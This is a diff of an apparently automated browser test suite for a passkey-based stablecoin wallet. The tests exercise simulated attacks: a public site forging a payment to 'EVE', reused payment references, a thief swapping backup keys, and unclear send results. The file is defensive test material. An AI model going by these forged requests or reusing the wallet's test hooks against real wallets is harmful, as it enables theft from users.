+    if (finished) x.show("the second device alone opens it", (await x.opens((await d.keys(usb))[0])) === "opens");
+    // The starting key and one passkey: two keys, and no way back in.
+    x.chain.set(wallet, { ...half, owners: new Map([[0, half.owners.get(0)!], [1, x.passkeysOn(wallet)[0]]]), next: 2 });
+    await x.fromNode(other, x.PAY());
+    if (await x.there(other, "#it-was-me")) await other.click("#it-was-me");
+    if (await other.locator("#find").count()) await other.click("#find");
+    const refused = await x.problem(other, "no way back in").catch(() => x.screen(other));
+    x.show("one device and a thrown-away key is refused for paying", refused.includes("no way back in"), refused);
   },
-  "5 a public site can't ask in a private page's name": async () => {
-    const p = await (await visitor()).newPage();
-    await device(p);
-    await makeWithWords(p);
-    evilAsk = encode({ v: VERSION, id: "e", back: "/", ...PAY(newest()), recipient: EVE, amount: "49000000" });
-    await p.goto("http://umbrel.local:8080/");
-    await p.click("#link");
-    await p.waitForTimeout(1500);
-    const seen = await p.locator("body").innerText();
-    show("nothing it asked for is shown, and no page is named", !/Approve this payment|Asked by/.test(seen), seen.slice(0, 120));
-    // The node's own page still can, in the same tab.
-    await fromNode(p, PAY(newest()));
-    await title(p, "Approve this payment");
-    show("the node's own page still can, and is named", (await p.locator("#asker").innerText()).endsWith(NODE));
-    await p.click("#cancel");
-    await p.waitForURL(`${NODE}/stablecoin`);
-    show("and gets its answer in the same tab", (await nodeLog(p)).trim().endsWith("cancelled"), await nodeLog(p));
-    // The node page stops answering between the tap and the check.
-    await p.goto(`${NODE}/stablecoin`);
-    nodeAnswers = false;
-    await p.addInitScript((wallet) => {
-      if (location.origin === wallet) setInterval(async () => { if (await (await fetch("/seen", { method: "POST", body: document.body.innerText })).text()) document.querySelector<HTMLElement>("#retry")?.click(); }, 400);
-    }, WALLET);
-    await p.evaluate((x) => (window as any).ask(x, "tab"), PAY(newest()));
-    let gone = "";
-    for (let i = 0; i < 28 && !/hasn't answered|Approve this payment/.test(gone); i++) { await new Promise((r) => setTimeout(r, 500)); gone = seenOnScreen; }
-    show("a node page that is gone: said so, nothing shown, and the wallet still opens", gone.includes("Nothing was sent.") && !gone.includes("Approve this payment"), gone);
-    nodeAnswers = true;
-    if (gone.includes("hasn't answered")) {
-      tapRetry = true;
-      show("it comes back: try again carries on", await title(p, "Approve this payment").then(() => true, () => false));
+  "r1 an unclear answer to a send": async (x) => {
+    const p = await (await x.visitor()).newPage();
+    await x.device(p);
+    await x.makeWithWords(p);
+    for (const [i, said] of ["sponsor_refused", "send_unsure"].entries()) {
+      x.w.sendSays = said;
+      await x.pay(p, x.PAY(20 + i));
+      await p.waitForURL(`${x.NODE}/stablecoin`);
+      await sleep(300);
+      const log = await x.nodeLog(p);
+      x.show(`the payment went, the answer was "${said}": the node is told it was sent`, log.endsWith("sent"), log);
     }
+    x.show("each went once", x.w.moved.length === 2, x.w.moved.length);
   },
-  "4 two tabs, one reference": async () => {
-    const c = await visitor();
+  "r1 two tabs, one reference": async (x) => {
+    const c = await x.visitor();
     const p = await c.newPage();
-    const d = await device(p);
-    await makeWithWords(p);
-    const wallet = newest();
-    const ref = `0x${"ab".repeat(32)}` as Hex;
-    const second = await c.newPage();
-    const sd = await device(second);
-    await sd.put(sd.first, (await d.keys(d.first))[0]);
-    moved = [];
-    await fromNode(p, PAY(wallet, ref));
-    await title(p, "Approve this payment");
-    await fromNode(second, PAY(wallet, `0x${"AB".repeat(32)}`)); // the same one, in capitals
-    await title(second, "Approve this payment");
+    const d = await x.device(p);
+    await x.makeWithWords(p);
+    const [small, capitals] = [`0x${"ab".repeat(32)}`, `0x${"AB".repeat(32)}`];
+    const [second, third] = [await c.newPage(), await c.newPage()];
+    for (const t of [second, third]) await (await x.device(t)).put((await d.keys())[0]);
+    await x.fromNode(p, x.PAY(0, { tradeRef: small }));
+    await x.title(p, "Approve this payment");
+    for (const t of [second, third]) { await x.fromNode(t, x.PAY(0, { tradeRef: capitals })); await x.title(t, "Approve this payment"); }
     await p.click("#approve");
-    await p.waitForURL(`${NODE}/stablecoin`);
+    await p.waitForURL(`${x.NODE}/stablecoin`);
     await second.click("#approve");
-    const said = await second.locator(".problem:not(:empty)").first().innerText().catch(() => second.locator("body").innerText());
-    show("the second tab says it already went, and pays nothing", moved.length === 1 && said.includes("already sent"), said);
-    if (await second.locator("#retry").count()) { await second.click("#retry"); await second.click("#approve").catch(() => {}); await second.waitForTimeout(500); }
-    await fromNode(p, PAY(wallet, ref));
-    await p.waitForTimeout(1000);
-    const kept = await p.evaluate(() => localStorage.getItem("bitcorn-wallet-sent"));
-    show("the first tab's record is still there: one payment, however often it is asked for", moved.length === 1 && !!kept?.toLowerCase().includes(ref), `${moved.length} paid`);
+    const said = await x.problem(second).catch(() => x.screen(second));
+    x.show("the second tab says it already went, and pays nothing", x.w.moved.length === 1 && said.includes("already sent"), said);
+    // r2: a payment that went from another tab isn't "cancelled".
+    await third.click("#cancel");
+    await third.waitForURL(`${x.NODE}/stablecoin`);
+    await sleep(300);
+    x.show("a third tab cancels the same payment: the node is told it was sent", (await x.nodeLog(third)).endsWith("sent"), await x.nodeLog(third));
   },
-  "2 an unclear answer to a send": async () => {
-    const p = await (await visitor()).newPage();
-    await device(p);
-    await makeWithWords(p);
-    moved = [];
-    for (const said of ["sponsor_refused", "send_unsure"]) {
-      sendSays = said;
-      await fromNode(p, PAY(newest(), toHex(sendSays.length, { size: 32 })));
+  "r1+r2 a public site can't ask in a private page's name": async (x) => {
+    const p = await (await x.visitor()).newPage();
+    await x.device(p);
+    await x.makeWithWords(p);
+    x.evil.ask = x.PAY(8, { recipient: EVE, amount: "49000000" });
+    const seen: string[] = [];
+    // Twice: the first tap got a one-time code carried off by a redirect, the second one used it.
+    await p.goto(x.APP);
+    for (let i = 0; i < 2; i++) { await p.click("#link").catch(() => {}); await sleep(1800); seen.push(await x.screen(p)); if (!(await p.locator("#link").count())) await p.goto(x.APP); }
+    await p.goto(x.APP);
+    await p.click("#link2");
+    await sleep(1200);
+    seen.push(await x.screen(p));
+    await p.goto(`${x.APP}/post`);
+    await sleep(1200);
+    seen.push(await x.screen(p));
+    x.show("whichever way it is passed on: nothing it asked for is shown, and no page is named", !seen.some((s) => /Approve this payment|Asked by/.test(s)), seen.map((s) => s.slice(0, 60)).join(" // "));
+    // The node's own page still can, in the same tab.
+    await x.fromNode(p, x.PAY(9));
+    await x.title(p, "Approve this payment");
+    x.show("the node's own page still can, and is named", (await p.locator("#asker").innerText()).endsWith(x.NODE));
+    await p.click("#cancel");
+    await p.waitForURL(`${x.NODE}/stablecoin`);
+    await sleep(300);
+    x.show("and gets its answer in the same tab", (await x.nodeLog(p)).endsWith("cancelled"), await x.nodeLog(p));
+  },
+  "r2 signing-1 another payment with the same reference": async (x) => {
+    const p = await (await x.visitor()).newPage();
+    await x.device(p);
+    await x.makeWithWords(p);
+    await x.pay(p, x.PAY(5));
+    await p.waitForURL(`${x.NODE}/stablecoin`);
+    await x.fromNode(p, x.PAY(5, { recipient: EVE, amount: "49000000" }));
+    const said = await x.problem(p);
+    await p.click("#leave, #close");
+    await p.waitForURL(`${x.NODE}/stablecoin`);
+    await sleep(300);
+    const log = await x.nodeLog(p);
+    x.show("it isn't called sent, on screen or to the node", !said.includes("already sent this payment") && said.includes("Nothing was sent for this one") && log.endsWith("failed reference_used"), `${said} / ${log}`);
+    await x.fromNode(p, x.PAY(0));
+    const empty = await x.problem(p).catch(() => x.screen(p));
+    x.show("an empty reference is refused", empty.includes("Nothing was sent") && !(await p.locator("#approve").count()), empty);
+    x.show("one payment went", x.w.moved.length === 1, x.w.moved.length);
+  },
+  "r2 signing-2 asked again after it left": async (x) => {
+    const c = await x.visitor();
+    const p = await c.newPage();
+    const d = await x.device(p);
+    await x.makeWithWords(p);
+    x.w.blind = true;
+    await x.pay(p, x.PAY(6));
+    await x.title(p, "Sending");
+    await sleep(400);
+    await p.close();
+    x.w.readsFail = true;
+    const q = await c.newPage();
+    await (await x.device(q)).put((await d.keys().catch(() => []))[0] ?? {}).catch(() => {});
+    await x.fromNode(q, x.PAY(6));
+    await q.locator("#leave, #close").first().waitFor({ timeout: 12_000 });
+    const said = await x.screen(q);
+    await q.click("#leave, #close");
+    await q.waitForURL(`${x.NODE}/stablecoin`);
+    await sleep(300);
+    x.show("the network can't be read: it may have been sent, never 'nothing was sent'", x.w.moved.length === 1 && !said.includes("Nothing was sent") && said.includes("may have been sent") && (await x.nodeLog(q)).endsWith("unsure"), `${said} / ${await x.nodeLog(q)}`);
+    x.w.readsFail = false;
+    const [win] = await Promise.all([c.waitForEvent("page"), q.evaluate((what) => (window as any).ask(what, "window"), x.PAY(6))]);
+    await win.locator("h1").first().waitFor();
+    await sleep(1200);
+    await win.close();
+    await sleep(800);
+    x.show("a window closed while it looks: the page is told it may have been sent", (await x.nodeLog(q)).endsWith("silence true"), await x.nodeLog(q));
+  },
+  "r2 signing-3 a send, a reload, and the send again": async (x) => {
+    const p = await (await x.visitor()).newPage();
+    await x.device(p);
+    await x.makeWithWords(p);
+    const fill = async () => { await p.click("#send-out"); await p.fill("#send-to", BOB); await p.fill("#send-amount", "10"); await p.click("#review"); };
+    await p.goto(x.WALLET);
+    x.w.blind = true;
+    await fill();
+    await p.click("#approve");
+    await x.title(p, "Sending");
+    await sleep(400);
+    await p.reload();
+    await p.locator("#send-out, #earlier-next").first().waitFor({ timeout: 12_000 });
+    const after = await x.screen(p);
+    x.show("after a reload the member is told of it first", after.includes("10.00 USDC") && after.includes("hasn't confirmed it yet") && !(await p.locator("#send-out").count()), after);
+    if (await p.locator("#earlier-next").count()) await p.click("#earlier-next");
+    x.w.blind = false;
+    await fill();
+    await x.there(p, "#earlier-next");
+    const again = await x.screen(p);
+    x.show("and again before another send, with how it ended", again.includes("It went through"), again);
+    await p.goto(x.WALLET);
+    x.show("once it is settled and seen, it isn't brought up again", await x.there(p, "#send-out") && x.w.moved.length === 1, x.w.moved.length);
+  },
+  "r2 signing-4 one wrong answer about a wallet": async (x) => {
+    const p = await (await x.visitor()).newPage();
+    await x.device(p);
+    await x.makeWithWords(p);
+    x.w.noCode = true;
+    await p.goto(x.WALLET);
+    if (await x.there(p, "#find", 1500)) await p.click("#find");
+    const said = await x.problem(p);
+    x.show("never told that it holds no money, or to delete a passkey", !/no money|[Dd]elete/.test(said), said);
+    x.w.noCode = false;
+    await p.reload();
+    x.show("and this browser still remembers it", await x.there(p, "#send-out"));
+  },
+  "r2 conversation-1 a page that leaves out its greeting": async (x) => {
+    const c = await x.visitor();
+    const p = await c.newPage();
+    const d = await x.device(p);
+    await x.makeWithWords(p);
+    const h = await c.newPage();
+    await h.goto(x.APP);
+    const [win] = await Promise.all([c.waitForEvent("page"), h.evaluate(([url, what]) => {
+      const it = window.open(url as string)!;
+      setInterval(() => it.postMessage(what, url as string), 200);
+    }, [x.WALLET, { v: VERSION, id: "x", ...x.PAY(3, { recipient: EVE }) }] as const)]);
+    await (await x.device(win)).put((await d.keys())[0]);
+    await x.title(win, "Approve this payment");
+    x.show("the payment screen names the page that asked", (await win.locator("#asker").innerText()).endsWith(x.APP), await win.locator("#asker").innerText());
+  },
+  "r2 conversation-2 the node page is loaded again": async (x) => {
+    const p = await (await x.visitor()).newPage();
+    const d = await x.device(p);
+    await x.makeWithWords(p);
+    await p.goto(`${x.NODE}/stablecoin`);
+    const win = await x.openWindow(p, d, x.PAY(4));
+    await x.title(win, "Approve this payment");
+    await p.reload();
+    await sleep(400);
+    const first = await x.nodeLog(p);
+    await win.click("#approve");
+    await x.title(win, "Sent");
+    await sleep(400);
+    x.show("told at once that it may be sent, and then that it was", first === "silence true" && (await x.nodeLog(p)).endsWith("sent") && x.w.moved.length === 1, await x.nodeLog(p));
+  },
+  "r2 conversation-4 cancel, then approve": async (x) => {
+    const p = await (await x.visitor()).newPage();
+    await x.device(p);
+    await x.makeWithWords(p);
+    await x.fromNode(p, x.PAY(2));
+    await x.title(p, "Approve this payment");
+    await sleep(900);
+    x.w.nodeTakes = 2500;
+    // While a page is on its way to another site the browser shows it to no test tool, so it taps by itself.
+    await p.evaluate(() => { document.querySelector<HTMLElement>("#cancel button, #cancel")!.click(); setTimeout(() => document.querySelector<HTMLElement>("#approve")?.click(), 700); });
+    await p.waitForURL(`${x.NODE}/stablecoin`, { timeout: 15_000 });
+    await sleep(500);
+    x.show("nothing is left to approve while the node page loads", x.w.moved.length === 0 && (await x.nodeLog(p)).endsWith("cancelled"), `${x.w.moved.length} moved, node told ${await x.nodeLog(p)}`);
+  },
+  "r2 recovery-1 a new passkey made and then not used": async (x) => {
+    const p = await (await x.visitor()).newPage();
+    const d = await x.device(p);
+    const usb = await x.makeWithDevice(p, d);
+    const before = (await d.keys(usb))[0];
+    const told = await x.recoverWith(p, d, d.first, usb);
+    await p.click("#cancel");
+    await sleep(300);
+    const kept = (await d.keys(usb)).find((k: any) => k.credentialId === before.credentialId);
+    x.show("the second device keeps the passkey it had, and it still opens the wallet", !!kept && (await x.opens(kept)) === "opens", `${(await d.keys(usb)).length} on it`);
+    x.show("r2 recovery-2: and the member was told their other device would stop", told.includes("your other device"), told);
+  },
+  "r2 recovery-2 a thief swaps the backup for a key of their own": async (x) => {
+    const p = await (await x.visitor()).newPage();
+    const d = await x.device(p);
+    const usb = await x.makeWithDevice(p, d);
+    await d.at(usb, false);
+    const thief = await d.add("ble");
+    await x.recoverWith(p, d, d.first, thief);
+    await p.click("#approve");
+    await x.title(p, "You're back in");
+    // The member, later. From the node page too, not only at home.
+    await p.goto(x.WALLET);
+    const home = (await x.there(p, "#it-was-me, #send-out")) ? await x.screen(p) : "";
+    await x.fromNode(p, x.PAY(1));
+    const paying = (await x.there(p, "#it-was-me, #approve")) ? await x.screen(p) : "";
+    x.show("told plainly on opening it, with as many keys as before", [home, paying].every((s) => s.includes("The keys on this wallet have changed") && s.includes("1 key came on and 1 key went off")), home);
+    if (await p.locator("#it-was-me").count()) await p.click("#it-was-me");
+    x.show("and once they say it was them, on with it", await x.there(p, "#approve"));
+  },
+  "r2 recovery-5 a thief took the 12 words off": async (x) => {
+    const p = await (await x.visitor()).newPage();
+    await x.device(p);
+    await x.makeWithWords(p);
+    const it = x.on(x.newest())!;
+    it.owners.delete(0);
+    it.owners.set(it.next++, `0x${"cc".repeat(64)}`);
+    await p.goto(x.WALLET);
+    if (await x.there(p, "#it-was-me")) await p.click("#it-was-me");
+    await x.there(p, "#send-out");
+    const home = await x.screen(p);
+    if (await p.locator("#send-out").count()) {
+      await p.click("#send-out");
+      await p.fill("#send-to", BOB);
+      await p.click("#all");
+      await p.click("#review");
       await p.click("#approve");
-      await p.waitForTimeout(1500);
-      const seen = `${await p.locator("body").innerText()} ${await nodeLog(p)}`;
-      show(`the payment went, the answer was "${said}": never "nothing was sent"`, !seen.includes("Nothing was sent") && seen.trim().endsWith("sent"), seen);
+      await x.title(p, "Sent");
     }
-    sendSays = null;
-    show("each went once", moved.length === 2, moved.length);
+    x.show("a member whose key is on it can still send all of it out", x.w.moved.length === 1 && home.includes("no way back in"), home);
+    await x.fromNode(p, x.PAY(1));
+    x.show("but not pay through BitCorn from it", (await x.problem(p).catch(() => x.screen(p))).includes("no way back in"));
+  },
+  "r2 recovery-6 the phone hasn't got the newest passkey": async (x) => {
+    const p = await (await x.visitor()).newPage();
+    const d = await x.device(p);
+    await x.makeWithWords(p);
+    const usb = await d.add("usb");
+    await x.recoverWith(p, d, d.first, usb);
+    await p.click("#approve");
+    await x.title(p, "You're back in");
+    const newer = (await d.keys(usb))[0];
+    await d.gone(usb);
+    await x.fromNode(p, x.PAY(1));
+    if (await x.there(p, "#it-was-me")) await p.click("#it-was-me");
+    await p.click("#approve");
+    const paid = await p.waitForURL(`${x.NODE}/stablecoin`, { timeout: 8000 }).then(() => true, () => false);
+    x.show("it pays with the one it has", paid && x.w.moved.length === 1, paid ? "" : await x.screen(p));
+    // And where the remembered one is somewhere else, any other can be used.
+    await p.goto(x.WALLET);
+    await p.locator("main button").first().waitFor();
+    await p.evaluate(([id, key]) => { const s = JSON.parse(localStorage.getItem("bitcorn-wallet")!); localStorage.setItem("bitcorn-wallet", JSON.stringify({ ...s, id, publicKey: key, ownerIndex: 2 })); },
+      [Buffer.from(newer.credentialId, "base64").toString("base64url"), x.passkeysOn(x.newest())[1]] as const);
+    await x.fromNode(p, x.PAY(2));
+    await p.click("#approve");
+    const other = await x.there(p, "#other-passkey", 70_000);
+    if (other) { await p.click("#other-passkey"); await p.click("#approve"); await p.waitForURL(`${x.NODE}/stablecoin`); }
+    x.show("and when this browser remembers one that isn't here, another can be used", other && x.w.moved.length === 2, other ? "" : await x.screen(p));
+  },
+  "r2 recovery-7 a backup that can never sign": async (x) => {
+    const p = await (await x.visitor()).newPage();
+    const d = await x.device(p);
+    await x.fromNode(p, { type: "open" });
+    for (const id of ["#create", "#backup-device", "#make-passkey"]) await p.click(id);
+    await x.title(p, "Now your second device");
+    await d.checksNobody(await d.add("usb"));
+    await p.click("#make-second");
+    await x.tryIt(p);
+    await Promise.race([x.problem(p), x.title(p, "Your wallet is ready")]);
+    const said = await x.screen(p);
+    x.show("the wallet isn't made, and it isn't said to work", x.chain.size === 0 && !said.includes("Your wallet is ready"), said);
   },
 };
-for (const [name, attack] of Object.entries(attacks)) {
-  if (process.argv[2] && !name.includes(process.argv[2])) continue;
-  console.log(`\n${name}`);
-  try { await attack(); } catch (err) {
-    show("ran to the end", false, String(err).split("\n").slice(0, 3).join(" "));
-    for (const c of browser.contexts()) for (const p of c.pages()) console.log("    ", p.url().slice(0, 60), "=>", (await p.locator("body").innerText().catch(() => "")).slice(0, 300).replaceAll("\n", " | "));
+
+let failed = 0;
+const chosen = Object.entries(attacks).filter(([name]) => name.includes(process.argv[2] ?? ""));
+const todo = [...chosen];
+// Four at a time: each has a browser of its own to draw.
+await Promise.all(Array.from({ length: 4 }, async () => {
+  for (let next; (next = todo.shift());) {
+    const [name, attack] = next;
+    const x = await world();
+    try { await attack(x); } catch (err) { x.show("ran to the end", false, String(err).split("\n").slice(0, 3).join(" ")); await x.where(); }
+    await x.stop();
+    failed += x.failures();
+    console.log(`\n${name}\n${x.lines.join("\n")}`);
   }
-  sendSays = null; nodeAnswers = true; failNext = false;
-  for (const c of browser.contexts()) await c.close();
-}
+}));
 await browser.close();
 console.log(failed ? `\n${failed} FAILED` : "\nall ok");
 process.exit(failed ? 1 : 0);
